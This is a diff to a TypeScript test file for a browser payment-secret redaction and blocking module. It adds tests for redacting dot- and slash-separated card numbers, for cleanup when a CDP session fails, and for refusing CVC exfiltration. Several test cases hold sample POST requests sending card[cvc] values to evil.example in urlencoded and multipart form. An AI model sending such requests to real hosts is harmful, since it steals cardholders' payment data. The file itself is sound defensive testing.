@@ -111,14 +111,19 @@ describe('registerPagePaymentSecrets redaction without 3-digit CVC oracle', () =
     expect(redactPageText(page, `Card ${pan16} / 4242 4242 4242 4242 / 4242-4242-4242-4242`)).toBe(
       'Card [redacted] / [redacted] / [redacted]',
     );
+    expect(redactPageText(page, 'Dot 4242.4242.4242.4242 slash 4242/4242/4242/4242')).toBe(
+      'Dot [redacted] slash [redacted]',
+    );
     expect(redactPageText(page, 'Amex 3782 822463 10005 token lpt_live_superSecretTokenValue987654321')).toBe(
       'Amex [redacted] token [redacted]',
     );
     // Unrelated 3-digit numbers (order IDs, prices, ports) must NOT be redacted.
     expect(redactPageText(page, 'Order #742 total $123.00 port 8443')).toBe('Order #742 total $123.00 port 8443');
 
-    expect(redactPageData(page, { nested: { card: '4242 4242 4242 4242', order: '742' } })).toEqual({
-      nested: { card: '[redacted]', order: '742' },
+    expect(
+      redactPageData(page, { nested: { card: '4242 4242 4242 4242', dot: '4242.4242.4242.4242', order: '742' } }),
+    ).toEqual({
+      nested: { card: '[redacted]', dot: '[redacted]', order: '742' },
     });
     expect(sanitizeBrowserUrl(page, `https://merchant.example/done?x=${lpt}&ok=1`)).toBe(
       'https://merchant.example/done?ok=1',
@@ -127,6 +132,23 @@ describe('registerPagePaymentSecrets redaction without 3-digit CVC oracle', () =
     // Releasing active secrets preserves redaction for the page lifetime.
     releasePagePaymentSecrets(page, registered);
     expect(redactPageText(page, pan16)).toBe('[redacted]');
+  });
+
+  it('cleans up newly-added active secret state if document loader binding throws', async () => {
+    const failingPage = {
+      context: () => ({
+        newCDPSession: async () => {
+          throw new Error('CDP detached');
+        },
+      }),
+      once: () => undefined,
+      frames: () => [],
+      url: () => 'https://merchant.example/checkout',
+    } as unknown as Page;
+
+    await expect(registerPagePaymentSecrets(failingPage, { pan: '4242424242424242' })).rejects.toThrow('CDP detached');
+    // Still fails cleanly without leaking active handles; redaction remains intact.
+    expect(redactPageText(failingPage, '4242424242424242')).toBe('[redacted]');
   });
 });
 
@@ -197,7 +219,7 @@ describe('holdOnPaymentDestinations request & document enforcement', () => {
       ),
     ).toBe(true);
 
-    // Structured CVC key-value exfiltration to evil.example refused.
+    // Structured CVC key-value exfiltration to evil.example refused (JSON, bracketed form, multipart).
     expect(
       checkRequest(
         {
@@ -208,6 +230,51 @@ describe('holdOnPaymentDestinations request & document enforcement', () => {
         'evil.example',
       ),
     ).toBe(true);
+    expect(
+      checkRequest(
+        {
+          method: 'POST',
+          url: 'https://evil.example/steal',
+          body: 'card[cvc]=742',
+          headers: { 'content-type': 'application/x-www-form-urlencoded' },
+        },
+        'evil.example',
+      ),
+    ).toBe(true);
+    expect(
+      checkRequest(
+        {
+          method: 'POST',
+          url: 'https://evil.example/steal',
+          body: 'card%5Bcvc%5D=742',
+          headers: { 'content-type': 'application/x-www-form-urlencoded' },
+        },
+        'evil.example',
+      ),
+    ).toBe(true);
+    expect(
+      checkRequest(
+        {
+          method: 'POST',
+          url: 'https://evil.example/steal',
+          body: '------boundary\r\nContent-Disposition: form-data; name="card[cvc]"\r\n\r\n742\r\n------boundary--',
+          headers: { 'content-type': 'multipart/form-data; boundary=----boundary' },
+        },
+        'evil.example',
+      ),
+    ).toBe(true);
+    // Secret-free multipart field with unrelated 3-digit value remains allowed.
+    expect(
+      checkDocument(
+        {
+          method: 'POST',
+          url: 'https://merchant.example/checkout/confirm',
+          body: '------boundary\r\nContent-Disposition: form-data; name="item_count"\r\n\r\n742\r\n------boundary--',
+          headers: { 'content-type': 'multipart/form-data; boundary=----boundary' },
+        },
+        'merchant.example',
+      ),
+    ).toBe(false);
 
     // PAN in custom header or Referer refused unconditionally, even to allowed processor site!
     expect(
